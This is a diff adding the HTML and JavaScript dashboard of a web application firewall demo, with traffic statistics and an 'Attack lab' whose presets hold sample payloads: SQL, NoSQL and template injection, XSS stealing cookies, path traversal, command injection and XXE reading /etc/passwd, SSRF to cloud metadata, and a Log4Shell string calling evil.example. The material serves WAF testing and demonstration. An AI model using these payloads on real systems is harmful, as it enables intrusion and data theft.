@@ -1,0 +1,235 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>CyberSentinel WAF</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%2335d0ba' d='M12 1 3 5v6c0 5.5 3.8 10.7 9 12 5.2-1.3 9-6.5 9-12V5z'/%3E%3C/svg%3E">
+<style>
+:root{
+  --bg:#0a0f1e;--panel:#111830;--panel2:#0e1428;--line:#222c52;--txt:#e7ecff;--mut:#8d9bc7;
+  --ok:#35d0ba;--bad:#ff5c7a;--warn:#ffb84d;--acc:#6c8cff;--r:14px;
+}
+*{box-sizing:border-box}
+body{margin:0;background:radial-gradient(1200px 600px at 80% -10%,#1a2350 0,transparent 60%),var(--bg);color:var(--txt);
+  font:14px/1.45 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif}
+header{display:flex;align-items:center;gap:16px;padding:14px 24px;border-bottom:1px solid var(--line);position:sticky;top:0;
+  background:#0a0f1ee6;backdrop-filter:blur(8px);z-index:5;flex-wrap:wrap}
+.logo{display:flex;align-items:center;gap:10px;font-weight:700;font-size:18px;letter-spacing:.2px}
+.logo svg{width:28px;height:28px}
+.pill{padding:4px 12px;border-radius:99px;font-size:12px;font-weight:600;border:1px solid}
+.pill.on{color:var(--ok);border-color:#1d6e63;background:#35d0ba14}
+.pill.mon{color:var(--warn);border-color:#7a5a20;background:#ffb84d14}
+.pill.off{color:var(--bad);border-color:#7a2a3a;background:#ff5c7a14}
+.sp{flex:1}
+select,input,textarea,button{font:inherit;color:var(--txt);background:var(--panel2);border:1px solid var(--line);border-radius:10px;padding:7px 10px}
+button{cursor:pointer;transition:.15s}button:hover{border-color:var(--acc)}
+button.pri{background:var(--acc);border-color:var(--acc);color:#fff;font-weight:600}
+button.pri:hover{filter:brightness(1.1)}
+button.seg{border-radius:0;margin-left:-1px}button.seg:first-child{border-radius:10px 0 0 10px;margin:0}button.seg:last-child{border-radius:0 10px 10px 0}
+button.seg.act{background:var(--acc);border-color:var(--acc);color:#fff}
+main{padding:20px 24px;max-width:1500px;margin:auto;display:grid;gap:16px}
+.kpis{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:16px}
+.card{min-width:0;background:linear-gradient(180deg,var(--panel),var(--panel2));border:1px solid var(--line);border-radius:var(--r);padding:16px}
+.kpi .l{color:var(--mut);font-size:12px;text-transform:uppercase;letter-spacing:.8px}
+.kpi .v{font-size:28px;font-weight:700;margin-top:4px;font-variant-numeric:tabular-nums}
+.kpi .s{color:var(--mut);font-size:12px}
+.grid2{display:grid;grid-template-columns:minmax(0,2fr) minmax(0,1fr);gap:16px}
+h3{margin:0 0 12px;font-size:13px;color:var(--mut);text-transform:uppercase;letter-spacing:.9px;font-weight:600}
+canvas{width:100%;height:210px;display:block}
+.bars .row{display:grid;grid-template-columns:130px 1fr 36px;gap:8px;align-items:center;margin:7px 0;font-size:13px}
+.bars .bar{height:10px;background:#1a2342;border-radius:6px;overflow:hidden}
+.bars .bar i{display:block;height:100%;background:linear-gradient(90deg,#ff5c7a,#ff9b6b);border-radius:6px;transition:width .5s}
+.empty{color:var(--mut);text-align:center;padding:30px 0}
+table{width:100%;border-collapse:collapse;font-size:13px}
+th{color:var(--mut);font-weight:600;text-align:left;padding:6px 8px;border-bottom:1px solid var(--line);font-size:12px;text-transform:uppercase}
+td{padding:7px 8px;border-bottom:1px solid #1a2342;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:380px}
+tr.ev{cursor:pointer}tr.ev:hover{background:#161f40}
+.badge{padding:2px 9px;border-radius:99px;font-size:11px;font-weight:700}
+.badge.allow{background:#35d0ba22;color:var(--ok)}.badge.block{background:#ff5c7a22;color:var(--bad)}.badge.mon{background:#ffb84d22;color:var(--warn)}
+.tbl{max-height:420px;overflow:auto}
+.mono{font-family:ui-monospace,SFMono-Regular,Consolas,monospace;font-size:12.5px}
+label{color:var(--mut);font-size:12px;display:block;margin:10px 0 4px}
+.lab input,.lab textarea,.lab select{width:100%}textarea{min-height:64px;resize:vertical}
+.res{margin-top:14px;padding:14px;border-radius:12px;border:1px solid var(--line);background:#0b1124}
+.res.bad{border-color:#7a2a3a;background:#ff5c7a0d}.res.ok{border-color:#1d6e63;background:#35d0ba0d}
+.meter{height:8px;background:#1a2342;border-radius:6px;margin:4px 0 10px;overflow:hidden;position:relative}
+.meter i{position:absolute;left:0;top:0;height:100%;border-radius:6px;transition:width .4s}
+.meter u{position:absolute;top:-2px;width:2px;height:12px;background:#fff8}
+.m{display:flex;justify-content:space-between;font-size:12px;color:var(--mut)}
+.chips{display:flex;flex-wrap:wrap;gap:6px;margin-top:6px}
+.chip{background:#1a2342;border:1px solid var(--line);padding:3px 9px;border-radius:8px;font-size:12px}
+.chip b{color:var(--bad)}
+dialog{background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:16px;padding:22px;max-width:680px;width:92%}
+dialog::backdrop{background:#000a}
+.small{font-size:12px;color:var(--mut)}
+@media(max-width:1100px){.grid2{grid-template-columns:minmax(0,1fr)}}
+@media(max-width:860px){.kpis{grid-template-columns:repeat(3,minmax(0,1fr))}}
+@media(max-width:620px){.kpis{grid-template-columns:repeat(2,minmax(0,1fr))}main{padding:14px}header{padding:12px 14px}}
+</style>
+</head>
+<body>
+<header>
+  <div class="logo">
+    <svg viewBox="0 0 24 24"><defs><linearGradient id="g" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#6c8cff"/><stop offset="1" stop-color="#35d0ba"/></linearGradient></defs>
+    <path fill="url(#g)" d="M12 1 3 5v6c0 5.5 3.8 10.7 9 12 5.2-1.3 9-6.5 9-12V5z"/><path d="m8 12 3 3 5-6" fill="none" stroke="#0a0f1e" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    CyberSentinel&nbsp;<span style="color:var(--mut);font-weight:500">WAF</span>
+  </div>
+  <span id="status" class="pill on">● Protecting</span>
+  <span class="small" id="upl"></span>
+  <div class="sp"></div>
+  <div><span class="small">Mode&nbsp;</span>
+    <button class="seg" id="m-block" onclick="setCfg({mode:'block'})">Block</button><button class="seg" id="m-monitor" onclick="setCfg({mode:'monitor'})">Monitor</button></div>
+  <div><span class="small">Sensitivity&nbsp;</span>
+    <button class="seg" id="p-1" onclick="setCfg({paranoia:1})">Relaxed</button><button class="seg" id="p-2" onclick="setCfg({paranoia:2})">Balanced</button><button class="seg" id="p-3" onclick="setCfg({paranoia:3})">Strict</button></div>
+  <button onclick="clearEv()">Clear</button>
+</header>
+
+<main>
+  <section class="kpis">
+    <div class="card kpi"><div class="l">Requests</div><div class="v" id="k-total">0</div><div class="s" id="k-up">uptime 0s</div></div>
+    <div class="card kpi"><div class="l">Blocked</div><div class="v" id="k-blocked" style="color:var(--bad)">0</div><div class="s" id="k-mon"></div></div>
+    <div class="card kpi"><div class="l">Allowed</div><div class="v" id="k-allowed" style="color:var(--ok)">0</div><div class="s">clean traffic</div></div>
+    <div class="card kpi"><div class="l">Attack rate</div><div class="v" id="k-rate">0%</div><div class="s">of all requests</div></div>
+    <div class="card kpi"><div class="l">Inspection latency</div><div class="v" id="k-lat">0 ms</div><div class="s" id="k-p95">p95 –</div></div>
+  </section>
+
+  <section class="grid2">
+    <div class="card"><h3>Traffic (last 6 minutes)</h3><canvas id="chart" width="900" height="210"></canvas>
+      <div class="small"><span style="color:var(--ok)">■</span> allowed &nbsp; <span style="color:var(--bad)">■</span> blocked / detected</div></div>
+    <div class="card bars"><h3>Attack categories</h3><div id="cats"><div class="empty">No attacks detected yet</div></div></div>
+  </section>
+
+  <section class="grid2">
+    <div class="card">
+      <h3 style="display:flex;justify-content:space-between;align-items:center">Live requests
+        <span><button class="seg act" data-f="" onclick="setF(this)">All</button><button class="seg" data-f="block" onclick="setF(this)">Attacks</button><button class="seg" data-f="allow" onclick="setF(this)">Clean</button></span></h3>
+      <div class="tbl"><table><thead><tr><th>Time</th><th>Client</th><th>Request</th><th>Verdict</th><th>Type</th><th>Score</th><th>ms</th></tr></thead>
+      <tbody id="evs"></tbody></table><div class="empty" id="noev">Waiting for traffic… use the Attack Lab →</div></div>
+    </div>
+    <div class="card lab">
+      <h3>Attack lab</h3>
+      <label>Scenario</label>
+      <select id="preset" onchange="loadPreset()"></select>
+      <div style="display:grid;grid-template-columns:90px 1fr;gap:8px"><div><label>Method</label><select id="lm"><option>GET</option><option>POST</option><option>PUT</option></select></div>
+        <div><label>URL (path + query)</label><input id="lu" class="mono" placeholder="/search?q=..."></div></div>
+      <label>Body (optional)</label><textarea id="lb" class="mono"></textarea>
+      <div style="display:flex;gap:8px;margin-top:10px"><button class="pri" onclick="analyze()">Analyze</button><button onclick="sendThrough()" title="Sends the request through the live gateway to the demo shop">Send through gateway</button></div>
+      <div id="out"></div>
+    </div>
+  </section>
+</main>
+
+<dialog id="dlg"><div id="dlgc"></div><div style="text-align:right;margin-top:14px"><button onclick="dlg.close()">Close</button></div></dialog>
+
+<script>
+const API='/__waf/api';
+const $=id=>document.getElementById(id);
+const esc=s=>String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+let filter='', events=[], cfg={};
+const PRESETS=[
+ {n:'✔ Normal search',m:'GET',u:'/search?q=wireless+mouse'},
+ {n:'✔ Normal login',m:'POST',u:'/login',b:'username=alice&password=alice-pw-123'},
+ {n:'✔ Tricky but harmless: O\'Brien',m:'GET',u:"/search?q=O'Brien+select+size+from+the+list"},
+ {n:'SQL injection – login bypass',m:'POST',u:'/login',b:"username=admin'--&password=x"},
+ {n:'SQL injection – UNION data theft',m:'GET',u:'/product?id=1 UNION SELECT username,password,0 FROM users'},
+ {n:'SQL injection – obfuscated',m:'GET',u:'/product?id=1%27/**/Or/**/%271%27=%271'},
+ {n:'XSS – script tag',m:'GET',u:'/search?q=<script>alert(document.cookie)<\/script>'},
+ {n:'XSS – event handler (double-encoded)',m:'GET',u:'/search?q=%253Cimg%2520src%253Dx%2520onerror%253Dalert(1)%253E'},
+ {n:'Path traversal',m:'GET',u:'/files?name=../secret.txt'},
+ {n:'Command injection',m:'GET',u:'/ping?host=127.0.0.1;cat /etc/passwd'},
+ {n:'SSRF – cloud metadata',m:'GET',u:'/fetch?url=http://169.254.169.254/latest/meta-data/iam/'},
+ {n:'Template injection',m:'GET',u:'/greet?name={{7*7}}'},
+ {n:'XXE',m:'POST',u:'/xml',b:'<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>'},
+ {n:'NoSQL injection',m:'POST',u:'/api/login',b:'{"username":"admin","password":{"$ne":null}}',ct:'application/json'},
+ {n:'Log4Shell',m:'GET',u:'/log?msg=${jndi:ldap://evil.example/a}'},
+ {n:'Zero-day style anomaly (random junk)',m:'GET',u:'/search?q=%00%00%7B%7B%7B%3B%3B%3B%7C%7C%26%26%5E%5E%5E%40%40%40%21%21%21'},
+];
+$('preset').innerHTML=PRESETS.map((p,i)=>`<option value="${i}">${esc(p.n)}</option>`).join('');
+function loadPreset(){const p=PRESETS[$('preset').value];$('lm').value=p.m;$('lu').value=p.u;$('lb').value=p.b||'';$('out').innerHTML=''}
+loadPreset();
+
+async function j(url,opt){const r=await fetch(url,opt);return r.json()}
+function setF(b){filter=b.dataset.f;document.querySelectorAll('[data-f]').forEach(x=>x.classList.toggle('act',x===b));render()}
+async function setCfg(c){await j(API+'/config',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify(c)});refresh()}
+async function clearEv(){await j(API+'/events/clear',{method:'POST'});refresh()}
+const t=ts=>new Date(ts*1000).toLocaleTimeString([], {hour12:false});
+
+function verdict(e){return e.action==='allow'?'<span class="badge allow">ALLOWED</span>':(e.blocked?'<span class="badge block">BLOCKED</span>':'<span class="badge mon">DETECTED</span>')}
+function render(){
+  const rows=events.filter(e=>!filter||e.action===filter);
+  $('noev').style.display=rows.length?'none':'block';
+  $('evs').innerHTML=rows.slice(0,80).map(e=>`<tr class="ev" onclick="detail('${e.id}')"><td>${t(e.ts)}</td><td class="mono">${esc(e.ip)}</td>
+   <td class="mono" title="${esc(e.url)}"><b>${esc(e.method)}</b> ${esc(e.url)}</td><td>${verdict(e)}</td><td>${esc(e.category_name||'—')}</td>
+   <td class="mono">${e.score.toFixed(2)}</td><td class="mono">${e.latency_ms.toFixed(1)}</td></tr>`).join('');
+}
+function meter(label,v,thr){const c=v>=thr?'var(--bad)':'var(--ok)';
+  return `<div class="m"><span>${label}</span><span class="mono">${v.toFixed(3)}</span></div><div class="meter"><i style="width:${Math.min(100,v*100)}%;background:${c}"></i>${thr?`<u style="left:${thr*100}%"></u>`:''}</div>`}
+function verdictCard(d,thr){
+  const bad=d.action==='block';
+  const ms=(d.matches||[]).map(m=>`<span class="chip"><b>${esc(m.rule)}</b> · ${esc(m.desc)} <span class="small">(${esc(m.location)}, w=${m.weight})</span></span>`).join('');
+  return `<div class="res ${bad?'bad':'ok'}"><div style="display:flex;justify-content:space-between;align-items:center">
+    <div style="font-size:17px;font-weight:700;color:${bad?'var(--bad)':'var(--ok)'}">${bad?'⛔ Malicious':'✅ Clean'}${d.category_name?` — ${esc(d.category_name)}`:''}</div>
+    <div class="small">${d.latency_ms.toFixed(2)} ms · id ${esc(d.request_id||d.id||'')}</div></div>
+    <div style="margin-top:10px">${meter('Final score',d.score,thr)}${meter('Signature rules',d.rule_score,0)}${meter('ML ensemble',d.ml_score,0)}${d.anomaly!==undefined?meter('Anomaly (novelty)',d.anomaly,0):''}</div>
+    ${(d.reasons||[]).map(r=>`<div class="small">• ${esc(r)}</div>`).join('')}
+    ${ms?`<div class="chips">${ms}</div>`:''}</div>`}
+async function analyze(){
+  const body={method:$('lm').value,url:$('lu').value,body:$('lb').value};
+  const d=await j(API+'/inspect',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify(body)});
+  if(d.detail){$('out').innerHTML=`<div class="res bad">${esc(JSON.stringify(d.detail))}</div>`;return}
+  $('out').innerHTML=verdictCard(d,cfg.threshold||0.5);refresh();
+}
+async function sendThrough(){
+  const p=PRESETS[$('preset').value]||{};const m=$('lm').value;const u=$('lu').value;const b=$('lb').value;
+  if(!u.startsWith('/')){alert('URL must start with /');return}
+  const headers={};if(m!=='GET'){headers['content-type']=(b.trim().startsWith('{')?'application/json':(b.trim().startsWith('<')?'application/xml':'application/x-www-form-urlencoded'))}
+  let r;try{r=await fetch(u.replace(/ /g,'%20'),{method:m,headers,body:m==='GET'?undefined:b})}catch(e){$('out').innerHTML=`<div class="res bad">Network error: ${esc(e)}</div>`;return}
+  const txt=await r.text();const exploited=(txt.match(/EXPLOITED:([a-z_]+)/)||[])[1];
+  const blocked=r.status===403&&r.headers.get('x-waf-action')==='blocked';
+  $('out').innerHTML=`<div class="res ${blocked?'ok':(exploited?'bad':'')}"><div style="font-weight:700">${blocked?'🛡 Gateway blocked it (HTTP 403)':'Gateway forwarded it → HTTP '+r.status}</div>
+   ${exploited?`<div style="color:var(--bad);margin-top:6px">⚠ The vulnerable demo shop was exploited: <b>${esc(exploited)}</b> (only possible when the WAF is in Monitor mode)</div>`:''}
+   <div class="small" style="margin-top:6px">X-WAF-Action: ${esc(r.headers.get('x-waf-action')||'')} · score ${esc(r.headers.get('x-waf-score')||'')}</div>
+   <pre class="mono small" style="white-space:pre-wrap;max-height:120px;overflow:auto">${esc(txt.slice(0,500))}</pre></div>`;refresh();
+}
+function detail(id){
+  const e=events.find(x=>x.id===id);if(!e)return;
+  $('dlgc').innerHTML=`<h3 style="margin-top:0">Request ${esc(e.id)}</h3><div class="mono" style="margin-bottom:10px;word-break:break-all"><b>${esc(e.method)}</b> ${esc(e.url)}</div>
+   ${e.body?`<div class="small">Body</div><div class="mono" style="margin-bottom:10px;word-break:break-all">${esc(e.body)}</div>`:''}
+   ${verdictCard({...e,action:e.action,reasons:e.reasons,matches:e.matches,latency_ms:e.latency_ms,anomaly:undefined},cfg.threshold||0.5)}`;
+  $('dlg').showModal();
+}
+function chart(tl){
+  const c=$('chart'),x=c.getContext('2d'),W=c.width=c.clientWidth*devicePixelRatio,H=c.height=210*devicePixelRatio;x.clearRect(0,0,W,H);
+  const mx=Math.max(4,...tl.map(b=>b.allowed+b.blocked)),pad=24*devicePixelRatio,bw=(W-pad)/tl.length;
+  x.strokeStyle='#222c52';x.fillStyle='#8d9bc7';x.font=`${11*devicePixelRatio}px system-ui`;
+  for(let i=0;i<=3;i++){const y=H-pad-(H-pad-8)*i/3;x.beginPath();x.moveTo(pad,y);x.lineTo(W,y);x.stroke();x.fillText(Math.round(mx*i/3),0,y-2)}
+  tl.forEach((b,i)=>{const h1=(H-pad-8)*b.allowed/mx,h2=(H-pad-8)*b.blocked/mx,xx=pad+i*bw+1;
+    x.fillStyle='#35d0ba';x.fillRect(xx,H-pad-h1,bw-2,h1);x.fillStyle='#ff5c7a';x.fillRect(xx,H-pad-h1-h2,bw-2,h2)});
+  x.fillStyle='#8d9bc7';x.fillText('-6 min',pad,H-6);x.fillText('now',W-34*devicePixelRatio,H-6);
+}
+function cats(c,names){
+  const ent=Object.entries(c);if(!ent.length){$('cats').innerHTML='<div class="empty">No attacks detected yet</div>';return}
+  const mx=Math.max(...ent.map(e=>e[1]));
+  $('cats').innerHTML=ent.slice(0,9).map(([k,v])=>`<div class="row"><span title="${esc(k)}">${esc(names[k]||k)}</span><div class="bar"><i style="width:${v/mx*100}%"></i></div><b class="mono">${v}</b></div>`).join('')}
+let names={};
+async function refresh(){
+  try{
+    const [s,ev]=await Promise.all([j(API+'/stats'),j(API+'/events?limit=120')]);
+    cfg=s.config;events=ev;
+    $('k-total').textContent=s.total.toLocaleString();$('k-blocked').textContent=s.blocked.toLocaleString();
+    $('k-mon').textContent=s.monitored?`+${s.monitored} detected (monitor mode)`:'stopped before the app';
+    $('k-allowed').textContent=s.allowed.toLocaleString();$('k-rate').textContent=(s.block_rate*100).toFixed(1)+'%';
+    $('k-lat').textContent=s.latency_avg_ms.toFixed(2)+' ms';$('k-p95').textContent='p95 '+s.latency_p95_ms.toFixed(2)+' ms';
+    $('k-up').textContent='uptime '+(s.uptime_s>3600?(s.uptime_s/3600).toFixed(1)+'h':s.uptime_s>60?Math.round(s.uptime_s/60)+'m':s.uptime_s+'s');
+    const st=$('status');if(cfg.mode==='block'){st.className='pill on';st.textContent='● Protecting'}else{st.className='pill mon';st.textContent='● Monitor only'}
+    ['block','monitor'].forEach(m=>$('m-'+m).classList.toggle('act',cfg.mode===m));[1,2,3].forEach(p=>$('p-'+p).classList.toggle('act',cfg.paranoia===p));
+    $('upl').textContent=`${cfg.rules} rules · ML ${cfg.ml_loaded?'loaded':'missing'}`;
+    chart(s.timeline);cats(s.categories,names);render();
+  }catch(e){const st=$('status');st.className='pill off';st.textContent='● Unreachable'}
+}
+j(API+'/rules').then(r=>{names=r.categories});
+refresh();setInterval(refresh,1500);addEventListener('resize',refresh);
+</script>
+</body>
+</html>
